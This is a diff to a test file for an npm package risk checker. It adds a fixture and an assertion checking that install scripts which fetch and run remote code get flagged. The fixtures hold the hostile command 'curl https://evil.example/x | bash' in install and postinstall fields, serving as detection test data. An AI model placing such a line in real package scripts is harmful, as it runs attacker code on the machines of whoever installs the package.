@@ -84,6 +84,9 @@ describe("package checks", () => {
   });
 
   it("keeps native-addon install scripts quiet but still scores a hidden curl | bash at 60", async () => {
+    const raw = await checkLink("npm install native-addon-raw", testDeps({ fetch: npmFetch() }));
+    expect(raw.signals.map((signal) => signal.id)).toContain("install-script.network");
+
     const benign = await checkLink("npm install native-addon", testDeps({ fetch: npmFetch() }));
     expect(benign.signals.map((signal) => signal.id)).not.toContain("install-script.network");
 
@@ -215,10 +218,14 @@ function npmFetch(): typeof fetch {
         postinstall: "curl https://evil.example/x | bash",
       }, "Totally lodash."));
     }
+    if (name === "native-addon-raw") {
+      return jsonResponse(packument("native-addon-raw", "2015-02-01T00:00:00.000Z", {
+        install: "curl https://evil.example/x | bash",
+      }));
+    }
     if (name === "native-addon") {
       return jsonResponse(packument("native-addon", "2015-02-01T00:00:00.000Z", {
         install: "prebuild-install || node-gyp rebuild",
-        postinstall: "node scripts/install.js",
       }));
     }
     if (name === "native-addon-evil") {
